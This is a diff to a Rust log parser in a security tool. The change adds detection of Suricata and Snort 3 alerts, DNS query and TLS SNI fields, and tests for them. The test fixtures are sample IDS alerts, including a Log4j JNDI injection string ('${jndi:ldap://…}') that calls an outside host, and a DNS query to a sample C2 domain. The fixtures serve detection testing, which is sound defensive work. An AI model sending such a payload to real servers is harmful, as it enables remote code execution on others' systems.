@@ -10,18 +10,16 @@
 //! attacks can often add members, as headers of a request, and must not push
 //! their own address out with them.
 
-use std::io::Write as _;
 use std::net::IpAddr;
 
 use wardeon_core::{Event, Limits, Severity, ecs, source, time};
 
-use super::{FILE, WEB_ACCESS, line, words};
+use super::sensor::{self, SNORT, SURICATA};
+use super::{FILE, WEB_ACCESS, line, words, written};
 use crate::json::{self, Broken, Value};
 
 /// The source of an event that does not say what wrote it.
 pub const JSON: &str = "json";
-/// The source of what Suricata writes.
-pub const SURICATA: &str = "suricata";
 
 /// Fields kept free for what rules need.
 const RESERVED: usize = 16;
@@ -84,14 +82,16 @@ enum Kind {
     Known(&'static str),
     /// The same if it is a number.
     Number(&'static str),
+    /// What a name server was asked for, or a list of it.
+    Asked,
     Own,
 }
 
 /// What the member `name`, in small letters, is.
 fn kind(name: &str) -> Kind {
     use Kind::{
-        From, FromPort, Host, Known, Level, Line, Message, Number, Own, Request, SomeHost, Source,
-        Status, Time, To, ToPort, Transport, Url,
+        Asked, From, FromPort, Host, Known, Level, Line, Message, Number, Own, Request, SomeHost,
+        Source, Status, Time, To, ToPort, Transport, Url,
     };
     match name {
         "@timestamp" => Time(9),
@@ -139,7 +139,8 @@ fn kind(name: &str) -> Kind {
         | "sourceips"
         | "httprequest.clientip"
         | "httprequest.remoteip" => From(8, "client.ip"),
-        "src_ip" | "srcip" | "source_ip" | "sourceip" | "id.orig_h" | "src" => From(7, "src_ip"),
+        "src_ip" | "srcip" | "source_ip" | "sourceip" | "id.orig_h" | "src" | "src_ap"
+        | "src_addr" => From(7, "src_ip"),
         "remote_addr"
         | "remoteaddr"
         | "remote_ip"
@@ -168,7 +169,9 @@ fn kind(name: &str) -> Kind {
         | "destination_ip"
         | "destinationip"
         | "id.resp_h"
-        | "dst" => To,
+        | "dst"
+        | "dst_ap"
+        | "dst_addr" => To,
         ecs::DESTINATION_PORT
         | "dest_port"
         | "dst_port"
@@ -269,7 +272,10 @@ fn kind(name: &str) -> Kind {
         "cmdline" | "command_line" | "commandline" => Known(ecs::PROCESS_COMMAND_LINE),
         "alert.signature" => Known(ecs::RULE_NAME),
         "alert.signature_id" => Known(ecs::RULE_ID),
+        "alert.category" => Known(ecs::RULE_CATEGORY),
         "dns.rrname" => Known(ecs::DNS_QUESTION),
+        "dns.query" | "dns.queries" => Asked,
+        "tls.sni" => Known(ecs::DESTINATION_DOMAIN),
         _ => Own,
     }
 }
@@ -337,8 +343,9 @@ struct Names<'e> {
     message: (u8, &'static str),
     source: u8,
     from: Option<(u8, IpAddr, &'static str)>,
-    /// Members of what Suricata writes.
+    /// Members of what Suricata writes, and of what Snort does.
     suricata: u8,
+    snort: u8,
     /// A member that says which of Graylog's formats this is, which is none
     /// of the program's if it is in one; and whether it has the other member
     /// each of those has to have.
@@ -392,7 +399,27 @@ impl Names<'_> {
                 self.version = Some(if value == "1.1" { "1.1" } else { "1.0" });
             }
             Kind::Own => {
-                self.suricata += u8::from(matches!(name, "event_type" | "flow_id"));
+                match name {
+                    // What belongs to no connection has no number of one.
+                    "event_type" | "flow_id" | "alert.gid" => {
+                        self.suricata = self.suricata.saturating_add(1);
+                    }
+                    "rule" if sensor::signature(value).is_some() => {
+                        self.snort = self.snort.saturating_add(2);
+                    }
+                    "pkt_num" | "pkt_gen" | "pkt_len" | "gid" | "sid" => {
+                        self.snort = self.snort.saturating_add(1);
+                    }
+                    _ => {}
+                }
+                self.keep(name, value);
+            }
+            Kind::Asked => {
+                match asked(value) {
+                    Some(name) => self.put(ecs::DNS_QUESTION, name),
+                    None if value.starts_with('[') => {}
+                    None => return self.put_known(ecs::DNS_QUESTION, name, value),
+                }
                 self.keep(name, value);
             }
             Kind::Known(to) => self.put_known(to, name, value),
@@ -414,13 +441,10 @@ impl Names<'_> {
             Kind::Line if value.bytes().all(|b| b.is_ascii_digit()) => self.keep(name, value),
             Kind::Line => self.message(5, name, value),
             Kind::Level => {
-                let suricata = name.starts_with("alert.");
-                let s = match value {
-                    "1" if suricata => Some(Severity::High),
-                    "2" if suricata => Some(Severity::Medium),
-                    "3" if suricata => Some(Severity::Low),
-                    _ if suricata => None,
-                    _ => urgency(value),
+                let s = if name.starts_with("alert.") {
+                    Some(sensor::urgency(value))
+                } else {
+                    urgency(value)
                 };
                 if let Some(s) = s {
                     self.event.set_severity(s);
@@ -533,12 +557,8 @@ impl Names<'_> {
     }
 
     fn put_address(&mut self, name: &str, ip: IpAddr) {
-        // The longest is `ffff:` eight times, which is 39.
         let mut text = [0u8; 48];
-        let mut left = text.as_mut_slice();
-        let fits = write!(left, "{ip}").is_ok();
-        let len = 48 - left.len();
-        if fits && let Some(Ok(ip)) = text.get(..len).map(std::str::from_utf8) {
+        if let Some(ip) = written(ip, &mut text) {
             self.put(name, ip);
         }
     }
@@ -569,6 +589,42 @@ impl Names<'_> {
         let (path, query) = path.split_once('?').unwrap_or((path, ""));
         self.put(ecs::URL_PATH, if path.is_empty() { "/" } else { path });
         self.put(ecs::URL_QUERY, query);
+    }
+
+    /// What Suricata saw, if that is an attack or something it stopped.
+    fn suricata(&mut self) {
+        let is = |name, value| self.event.field(name) == Some(value);
+        let (category, stopped) = if is("event_type", "alert") {
+            // A signature may let pass what another one stops.
+            let stopped = is("alert.action", "blocked") || is("verdict.action", "drop");
+            ("intrusion_detection", stopped)
+        } else if is("event_type", "drop") {
+            ("network", true)
+        } else {
+            return;
+        };
+        self.put(ecs::EVENT_CATEGORY, category);
+        self.put(ecs::EVENT_TYPE, if stopped { "denied" } else { "allowed" });
+    }
+
+    /// What version 3 of Snort saw. It writes of attacks only.
+    fn snort(&mut self, text: &mut String) {
+        let get = |name| self.event.field(name);
+        let id = get("sid").or_else(|| sensor::signature(get("rule")?));
+        copy(id, text);
+        self.put(ecs::RULE_ID, text);
+        copy((self.message.0 > 0).then(|| self.event.message()), text);
+        self.put(ecs::RULE_NAME, text);
+        copy(self.event.field("class").filter(|c| *c != "none"), text);
+        self.put(ecs::RULE_CATEGORY, text);
+        let s = sensor::urgency(self.event.field("priority").unwrap_or(""));
+        self.event.set_severity(s);
+        let passed = self
+            .event
+            .field(ecs::EVENT_ACTION)
+            .is_none_or(sensor::allowed);
+        self.put(ecs::EVENT_CATEGORY, "intrusion_detection");
+        self.put(ecs::EVENT_TYPE, if passed { "allowed" } else { "denied" });
     }
 
     /// Adds what only all members together say.
@@ -603,6 +659,10 @@ impl Names<'_> {
         }
         if self.suricata >= 2 {
             self.event.set_source(SURICATA);
+            self.suricata();
+        } else if self.snort >= 3 {
+            self.event.set_source(SNORT);
+            self.snort(text);
         } else if web
             && has(self.event, ecs::URL_PATH)
             && !has(self.event, ecs::RULE_ID)
@@ -619,6 +679,18 @@ impl Names<'_> {
             self.event.set_message(text);
         }
     }
+}
+
+fn copy(from: Option<&str>, into: &mut String) {
+    into.clear();
+    into.push_str(from.unwrap_or(""));
+}
+
+/// The name asked for in a list such as `[{"rrname":"example.com","rrtype":"A"}]`.
+fn asked(list: &str) -> Option<&str> {
+    let (_, rest) = list.split_once(r#""rrname":""#)?;
+    let (name, _) = rest.split_once('"')?;
+    (!name.contains('\\')).then_some(name)
 }
 
 /// Says in `into` what `event`, which has no message, is about: the fields
@@ -730,6 +802,7 @@ pub fn read<'t>(
         source: if named { u8::MAX } else { 0 },
         from: None,
         suricata: 0,
+        snort: 0,
         version: None,
         short: false,
         long: 0,
@@ -888,6 +961,7 @@ mod tests {
             ],
         );
         assert_eq!(suricata.severity(), Severity::High);
+        assert_eq!(suricata.field(ecs::EVENT_TYPE), Some("allowed"));
         let zeek = line(
             r#"{"ts":1798801199.25,"uid":"CHhAvVGS1DHFjwGM9","id.orig_h":"fe80:0:0::1","id.orig_p":5,"id.resp_h":"192.0.2.1","id.resp_p":53,"proto":"udp","query":"evil.example"}"#,
         );
@@ -898,6 +972,120 @@ mod tests {
             &[("uid", "CHhAvVGS1DHFjwGM9"), (ecs::SOURCE_IP, "fe80::1")],
         );
         assert_eq!(zeek.field(ecs::USER_ID), None);
+    }
+
+    /// As version 7.0.3 of Suricata wrote it of packets made for it.
+    #[test]
+    fn what_suricata_saw() {
+        let blocked = line(
+            r#"{"timestamp":"2027-01-01T10:59:59.039999+0000","flow_id":2013273295445181,"pcap_cnt":4,"event_type":"alert","src_ip":"203.0.113.7","src_port":51234,"dest_ip":"192.0.2.1","dest_port":80,"proto":"TCP","pkt_src":"wire/pcap","tx_id":0,"alert":{"action":"blocked","gid":1,"signature_id":2034567,"rev":2,"signature":"ET EXPLOIT [Example] Log4j jndi, in the URI","category":"Attempted Administrator Privilege Gain","severity":1,"metadata":{"affected_product":["Any"],"attack_target":["Server"],"cve":["CVE_2021_44228"],"mitre_tactic_id":["TA0001"],"mitre_technique_id":["T1190"],"signature_severity":["Critical"]}},"http":{"hostname":"shop.example","url":"/?x=${jndi:ldap://203.0.113.9/a}","http_user_agent":"curl/8","http_method":"GET","protocol":"HTTP/1.1","length":0},"app_proto":"http","direction":"to_server","flow":{"pkts_toserver":3,"pkts_toclient":1,"bytes_toserver":251,"bytes_toclient":54,"start":"2027-01-01T10:59:59.009999+0000","src_ip":"203.0.113.7","dest_ip":"192.0.2.1","src_port":51234,"dest_port":80}}"#,
+        );
+        is(
+            &blocked,
+            SURICATA,
+            "ET EXPLOIT [Example] Log4j jndi, in the URI",
+            &[
+                (ecs::EVENT_CATEGORY, "intrusion_detection"),
+                (ecs::EVENT_TYPE, "denied"),
+                (ecs::RULE_ID, "2034567"),
+                (ecs::RULE_CATEGORY, "Attempted Administrator Privilege Gain"),
+                (ecs::SOURCE_IP, "203.0.113.7"),
+                (ecs::URL_DOMAIN, "shop.example"),
+                (ecs::URL_QUERY, "x=${jndi:ldap://203.0.113.9/a}"),
+                ("alert.metadata.mitre_technique_id", "T1190"),
+            ],
+        );
+        let asked = line(
+            r#"{"timestamp":"2027-01-01T10:59:59.209999+0000","flow_id":2027840839607384,"pcap_cnt":21,"event_type":"alert","src_ip":"10.0.0.5","src_port":40000,"dest_ip":"192.0.2.53","dest_port":53,"proto":"UDP","pkt_src":"wire/pcap","tx_id":0,"alert":{"action":"allowed","gid":1,"signature_id":2034568,"rev":1,"signature":"ET MALWARE Observed DNS Query to C2 Domain (evil .example)","category":"Domain Observed Used for C2 Detected","severity":1,"metadata":{"signature_severity":["Major"]}},"dns":{"query":[{"type":"query","id":7,"rrname":"evil.example","rrtype":"A","tx_id":0,"opcode":0}]},"app_proto":"dns","direction":"to_server","flow":{"pkts_toserver":1,"pkts_toclient":0,"bytes_toserver":72,"bytes_toclient":0,"start":"2027-01-01T10:59:59.209999+0000","src_ip":"10.0.0.5","dest_ip":"192.0.2.53","src_port":40000,"dest_port":53}}"#,
+        );
+        is(
+            &asked,
+            SURICATA,
+            "ET MALWARE Observed DNS Query to C2 Domain (evil .example)",
+            &[
+                (ecs::EVENT_TYPE, "allowed"),
+                (ecs::RULE_CATEGORY, "Domain Observed Used for C2 Detected"),
+                (ecs::DNS_QUESTION, "evil.example"),
+                (ecs::SOURCE_IP, "10.0.0.5"),
+            ],
+        );
+        // Version 8 has another list, and says what became of the packet.
+        let e = line(
+            r#"{"event_type":"alert","src_ip":"10.0.0.5","alert":{"action":"allowed","gid":1,"signature":"x","severity":4},"verdict":{"action":"drop"},"dns":{"version":3,"queries":[{"rrname":"a.example","rrtype":"A"}]},"tls":{"sni":"b.example"}}"#,
+        );
+        let want = [
+            (ecs::EVENT_TYPE, "denied"),
+            (ecs::DNS_QUESTION, "a.example"),
+            (ecs::DESTINATION_DOMAIN, "b.example"),
+        ];
+        is(&e, SURICATA, "x", &want);
+        assert_eq!(e.severity(), Severity::Info);
+        let e = line(
+            r#"{"flow_id":1,"event_type":"drop","src_ip":"203.0.113.7","drop":{"len":60,"reason":"rules"}}"#,
+        );
+        let want = [
+            (ecs::EVENT_CATEGORY, "network"),
+            (ecs::EVENT_TYPE, "denied"),
+        ];
+        assert_eq!(want.map(|(n, _)| e.field(n)), want.map(|(_, v)| Some(v)));
+        let e = line(r#"{"flow_id":1,"event_type":"flow","src_ip":"203.0.113.7"}"#);
+        assert_eq!(e.field(ecs::EVENT_CATEGORY), None);
+        // Any program may call what happened that.
+        let e = line(r#"{"event_type":"alert","msg":"m"}"#);
+        is(&e, FILE, "m", &[("event_type", "alert")]);
+        // A name server of its own may write one name.
+        let e = line(r#"{"dns.query":"c.example","msg":"m"}"#);
+        is(&e, FILE, "m", &[(ecs::DNS_QUESTION, "c.example")]);
+        for odd in ["[]", r#"[{"rrname":""}]"#, r#"[{"rrname":"a\"b"}]"#] {
+            let e = line(&format!(r#"{{"dns":{{"query":{odd}}},"msg":"m"}}"#));
+            assert_eq!(e.field(ecs::DNS_QUESTION), None, "{odd}");
+        }
+    }
+
+    /// In the members it writes unless told otherwise, and in those it can.
+    #[test]
+    fn what_version_3_of_snort_saw() {
+        let few = line(
+            r#"{ "timestamp" : "06/25-00:26:20.486018", "pkt_num" : 1, "proto" : "UDP", "pkt_gen" : "raw", "pkt_len" : 41, "dir" : "C2S", "src_ap" : "127.0.0.1:36965", "dst_ap" : "127.0.0.1:31337", "rule" : "1:1000001:1", "class" : "none", "action" : "would_drop" }"#,
+        );
+        is(
+            &few,
+            SNORT,
+            "would_drop",
+            &[
+                (ecs::RULE_ID, "1000001"),
+                (ecs::EVENT_CATEGORY, "intrusion_detection"),
+                (ecs::EVENT_TYPE, "allowed"),
+                (ecs::NETWORK_TRANSPORT, "udp"),
+                (ecs::SOURCE_IP, "127.0.0.1"),
+                (ecs::SOURCE_PORT, "36965"),
+                (ecs::DESTINATION_IP, "127.0.0.1"),
+                (ecs::DESTINATION_PORT, "31337"),
+            ],
+        );
+        assert_eq!(few.severity(), Severity::Info);
+        for name in [ecs::RULE_NAME, ecs::RULE_CATEGORY] {
+            assert_eq!(few.field(name), None, "{name}");
+        }
+        let all = line(
+            r#"{ "pkt_num" : 1, "src_addr" : "203.0.113.7", "src_port" : 51234, "dst_addr" : "192.0.2.1", "dst_port" : 80, "gid" : 1, "sid" : 58722, "rev" : 6, "msg" : "SERVER-OTHER Apache Log4j attempt", "class" : "Attempted User Privilege Gain", "priority" : 1, "action" : "drop" }"#,
+        );
+        is(
+            &all,
+            SNORT,
+            "SERVER-OTHER Apache Log4j attempt",
+            &[
+                (ecs::RULE_ID, "58722"),
+                (ecs::RULE_NAME, "SERVER-OTHER Apache Log4j attempt"),
+                (ecs::RULE_CATEGORY, "Attempted User Privilege Gain"),
+                (ecs::EVENT_TYPE, "denied"),
+                (ecs::SOURCE_IP, "203.0.113.7"),
+                (ecs::DESTINATION_IP, "192.0.2.1"),
+            ],
+        );
+        assert_eq!(all.severity(), Severity::High);
+        let e = line(r#"{"sid":4,"gid":5,"class":"x","msg":"a program of its own"}"#);
+        assert_eq!((e.source(), e.field(ecs::RULE_ID)), (FILE, None));
     }
 
     #[test]
